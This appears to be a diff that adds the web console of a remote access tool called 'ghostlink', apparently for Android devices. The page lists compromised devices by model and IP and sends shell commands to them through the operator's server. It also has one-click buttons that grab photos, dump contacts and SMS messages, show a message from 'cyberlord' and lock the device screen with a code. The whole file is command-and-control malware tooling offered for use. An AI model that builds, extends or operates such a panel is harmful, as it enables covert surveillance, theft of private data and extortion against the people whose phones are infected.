@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>ghostlink — console</title>
+<style>
+body{background:#0d1117;color:#c9d1d9;font:13px/1.5 ui-monospace,monospace;padding:14px;max-width:820px;margin:auto}
+h1{color:#7ee787;font-size:17px;border-bottom:1px solid #30363d;padding-bottom:8px}
+select,input,button{background:#161b22;border:1px solid #30363d;color:#c9d1d9;
+  padding:9px;border-radius:6px;font:13px ui-monospace,monospace;width:100%}
+button{background:#238636;border:0;color:#fff;font-weight:600;cursor:pointer;margin-top:8px}
+button.blue{background:#1f6feb}
+.row{display:flex;gap:8px}.row>*{flex:1}
+#log{background:#010409;border:1px solid #30363d;border-radius:6px;padding:10px;
+  height:46vh;overflow:auto;margin-top:10px;white-space:pre-wrap;word-break:break-all}
+.c{color:#79c0ff}.o{color:#8b949e}.e{color:#ff7b72}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}
+.chips button{width:auto;margin:0;padding:6px 10px;font-size:12px;background:#21262d}
+.note{color:#8b949e;font-size:12px}
+a{color:#58a6ff}
+</style></head><body>
+<h1>ghostlink — remote console</h1>
+<p class="note">Pick a device, then run commands. <a href="/control">control</a> · <a href="/dash">hits</a></p>
+
+<select id="dev"><option value="">— loading devices —</option></select>
+<p class="note" id="meta"></p>
+
+<div class="row">
+  <input id="cmd" placeholder="command… (blank = sh)" autocomplete="off">
+  <button style="width:90px" onclick="run()">Run</button>
+</div>
+
+<div class="chips">
+  <button onclick="q('info')">info</button>
+  <button onclick="q('!id')">id</button>
+  <button onclick="q('!getprop ro.product.model')">model</button>
+  <button onclick="q('!ip addr')">ip</button>
+  <button onclick="q('!pm list packages -3')">apps</button>
+  <button onclick="q('photo 10')">grab 10 photos</button>
+  <button onclick="q('contacts')">contacts</button>
+  <button onclick="q('smsdump')">sms</button>
+  <button onclick="q('toast Hello from cyberlord')">toast</button>
+  <button onclick="q('lock LOCKED-1234')">lock screen</button>
+  <button onclick="q('unlock')">unlock</button>
+</div>
+
+<div id="log"></div>
+
+<script>
+const $=id=>document.getElementById(id);
+const log=(t,c)=>{const d=document.createElement("div");d.className=c||"";d.textContent=t;
+  $("log").appendChild(d);$("log").scrollTop=$("log").scrollHeight;};
+
+async function loadDevs(){
+  const r=await fetch("/api/devices");const j=await r.json();
+  const s=$("dev");s.innerHTML="";
+  if(!j.devices.length){s.innerHTML='<option value="">no devices yet</option>';return;}
+  for(const d of j.devices){
+    const o=document.createElement("option");
+    o.value=d.sid;
+    o.textContent=(d.model||d.ua||"device").slice(0,50)+"  ·  "+d.ip+"  ·  "+d.sid;
+    s.appendChild(o);
+  }
+  s.onchange=()=>{ $("meta").textContent=s.value?("sid "+s.value):""; $("log").innerHTML=""; };
+  if(!s.value){ s.selectedIndex=0; s.onchange(); }
+}
+loadDevs(); setInterval(loadDevs, 15000);
+
+function q(c){ $("cmd").value=c; run(); }
+
+async function run(){
+  const sid=$("dev").value, cmd=$("cmd").value.trim();
+  if(!sid) return log("pick a device first","e");
+  if(!cmd) return;
+  $("cmd").value="";
+  log("$ "+cmd,"c");
+  const r=await fetch("/api/shellrun",{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({sid,cmd})});
+  const j=await r.json();
+  if(!j.ok) log("✗ "+(j.err||"failed"),"e");
+}
+
+let seen=0;
+async function poll(){
+  const sid=$("dev").value; if(!sid) return;
+  try{
+    const r=await fetch("/api/shellout?sid="+sid+"&t="+Date.now());
+    const j=await r.json();
+    const rows=j.rows||[];
+    for(let i=seen;i<rows.length;i++){
+      log(rows[i].out||"(no output)","o");
+    }
+    seen=rows.length;
+  }catch(e){}
+}
+$("dev").addEventListener("change",()=>{seen=0;});
+setInterval(poll,2000);
+$("cmd").addEventListener("keydown",e=>{if(e.key==="Enter")run();});
+</script>
+</body></html>
